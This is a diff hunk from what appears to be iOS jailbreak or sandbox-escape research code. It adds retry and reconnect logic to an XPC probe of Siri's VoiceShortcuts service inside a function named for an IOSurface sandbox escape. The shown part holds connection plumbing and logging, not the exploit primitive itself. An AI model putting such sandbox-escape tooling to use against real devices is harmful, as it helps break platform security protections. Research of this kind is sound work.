@@ -49740,11 +49740,13 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
             : [NSXPCInterface interfaceWithProtocol:@protocol(JB76VoiceShortcuts)];
         log([NSString stringWithFormat:@"JB76: EE0 protocol=%s", realProto ? "VCVoiceShortcutManagerXPCInterface(real)" : "JB76VoiceShortcuts(local)"]);
 
+        __block BOOL xpc_interrupted = NO;
         [xpcConn setRemoteObjectInterface:iface];
-        [xpcConn setInterruptionHandler:^{ log(@"JB76: !! XPC INTERRUPTED"); }];
+        [xpcConn setInterruptionHandler:^{ log(@"JB76: !! XPC INTERRUPTED"); xpc_interrupted = YES; }];
         [xpcConn setInvalidationHandler:^{ log(@"JB76: !! XPC INVALIDATED"); }];
         [xpcConn resume];
         log(@"JB76: EE0 XPC connection resumed");
+        usleep(500000);
 
         id<JB76VoiceShortcuts> proxy = [xpcConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
             log([NSString stringWithFormat:@"JB76: EE0 proxy error: %@ %ld", e.domain, (long)e.code]);
@@ -49759,8 +49761,35 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
             dispatch_semaphore_signal(sem0);
         }];
         BOOL t0 = dispatch_semaphore_wait(sem0, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0;
+        if (t0 && xpc_interrupted) {
+            log(@"JB76: EE0 attempt 1 failed (INTERRUPTED), retrying with fresh connection...");
+            [xpcConn invalidate];
+            usleep(1000000);
+            xpc_interrupted = NO;
+            xpcConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
+                                            withObject:@"com.apple.siri.VoiceShortcuts.xpc"
+                                            withObject:nil];
+            [xpcConn setRemoteObjectInterface:iface];
+            [xpcConn setInterruptionHandler:^{ log(@"JB76: !! XPC INTERRUPTED (retry)"); xpc_interrupted = YES; }];
+            [xpcConn setInvalidationHandler:^{ log(@"JB76: !! XPC INVALIDATED (retry)"); }];
+            [xpcConn resume];
+            usleep(1000000);
+            proxy = [xpcConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
+                log([NSString stringWithFormat:@"JB76: EE0 proxy error (retry): %@ %ld", e.domain, (long)e.code]);
+            }];
+            shortcutCount = nil;
+            ctrlErr = nil;
+            dispatch_semaphore_t sem0r = dispatch_semaphore_create(0);
+            [proxy getVoiceShortcutsWithCompletion:^(NSArray *shortcuts, NSError *error) {
+                if (shortcuts) shortcutCount = @(shortcuts.count);
+                if (error) ctrlErr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
+                dispatch_semaphore_signal(sem0r);
+            }];
+            t0 = dispatch_semaphore_wait(sem0r, dispatch_time(DISPATCH_TIME_NOW, 10 * NSEC_PER_SEC)) != 0;
+        }
         if (t0) {
-            log(@"JB76: EE0 getVoiceShortcuts -> TIMEOUT 8s");
+            log(@"JB76: EE0 getVoiceShortcuts -> TIMEOUT (both attempts)");
+            log(@"JB76: EE0 NOTE: needs com.apple.developer.siri entitlement");
             results[@"verdict"] = @"XPC_FAIL_timeout";
             done(results); return;
         }
